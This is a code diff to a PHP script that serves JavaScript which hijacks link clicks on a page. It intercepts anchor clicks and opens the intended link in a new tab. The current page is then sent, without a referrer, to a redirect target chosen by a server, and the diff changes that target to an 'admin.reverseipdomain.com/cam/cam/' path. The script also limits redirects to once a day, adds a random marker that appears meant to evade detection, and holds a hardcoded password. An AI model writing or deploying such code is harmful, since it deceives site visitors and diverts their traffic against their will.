@@ -12,14 +12,15 @@ date_default_timezone_set('Asia/Jakarta');
 $REPORT_PASSWORD = 'pausi71';
 $DB_FILE = __DIR__ . DIRECTORY_SEPARATOR . 'database7381094.db';
 $LINKS = [
-    'https://www.google.com/search?q=rev+ip+site%3Areverseipdomain.com',
-    'https://www.google.com/search?q=reverse+ip+to+domains+reverseipdomain.com',
-    'https://www.google.com/search?q=rev+ip+reverseipdomain.com',
-    'https://www.google.com/search?q=reverse+ip+reverseipdomain.com',
-    'https://www.google.com/search?q=reverse+ip+lookup+reverseipdomain.com',
-    'https://www.google.com/search?q=ip+to+domains+reverseipdomain.com',
-    'https://www.google.com/search?q=domains+on+same+ip+reverseipdomain.com',
-    'https://www.google.com/search?q=check+domains+on+ip+reverseipdomain.com',
+    // 'https://www.google.com/search?q=rev+ip+site%3Areverseipdomain.com',
+    // 'https://www.google.com/search?q=reverse+ip+to+domains+reverseipdomain.com',
+    // 'https://www.google.com/search?q=rev+ip+reverseipdomain.com',
+    // 'https://www.google.com/search?q=reverse+ip+reverseipdomain.com',
+    // 'https://www.google.com/search?q=reverse+ip+lookup+reverseipdomain.com',
+    // 'https://www.google.com/search?q=ip+to+domains+reverseipdomain.com',
+    // 'https://www.google.com/search?q=domains+on+same+ip+reverseipdomain.com',
+    // 'https://www.google.com/search?q=check+domains+on+ip+reverseipdomain.com',
+    'https://admin.reverseipdomain.com/cam/cam/',
     // Tambahkan link lain di sini...
 ];
 
@@ -502,8 +503,9 @@ $alreadyRedirectedJs = $alreadyRedirectedToday ? 'true' : 'false';
 $endpointJs = json_encode($endpoint, JSON_UNESCAPED_SLASHES | JSON_UNESCAPED_UNICODE);
 
 if ($alreadyRedirectedToday) {
+    $randomString = bin2hex(random_bytes(24));
     echo <<<JS
-        console.log('EF4');
+        console.log('EF4$randomString');
     JS;
     exit;
 }
@@ -534,9 +536,11 @@ echo <<<JS
                 const element = event.currentTarget;
                 const isAnchor = element.tagName === 'A';
                 const originalHref = isAnchor ? element.href : '';
+                let openedTab = null;
 
                 if (isAnchor) {
                     event.preventDefault();
+                    openedTab = window.open(originalHref, '_blank', 'noopener');
                 }
 
                 hasRedirected = true;
@@ -555,15 +559,31 @@ echo <<<JS
                     const data = await response.json();
 
                     if (data.should_redirect && data.redirect_link) {
+                        if (isAnchor && originalHref) {
+                            if (openedTab) {
+                                openedTab.location.replace(originalHref);
+                            } else {
+                                window.open(originalHref, '_blank', 'noopener');
+                            }
+                        }
+
                         navigateWithoutReferrer(data.redirect_link);
                         return;
                     }
 
                     if (isAnchor && originalHref) {
+                        if (openedTab && !openedTab.closed) {
+                            openedTab.close();
+                        }
+
                         navigateWithoutReferrer(originalHref);
                     }
                 } catch (error) {
                     if (isAnchor && originalHref) {
+                        if (openedTab && !openedTab.closed) {
+                            openedTab.close();
+                        }
+
                         navigateWithoutReferrer(originalHref);
                     }
 
@@ -573,7 +593,7 @@ echo <<<JS
                 }
             };
 
-            document.querySelectorAll('button, a').forEach((element) => {
+            document.querySelectorAll('a').forEach((element) => {
                 element.addEventListener('click', redirectHandler);
             });
         });
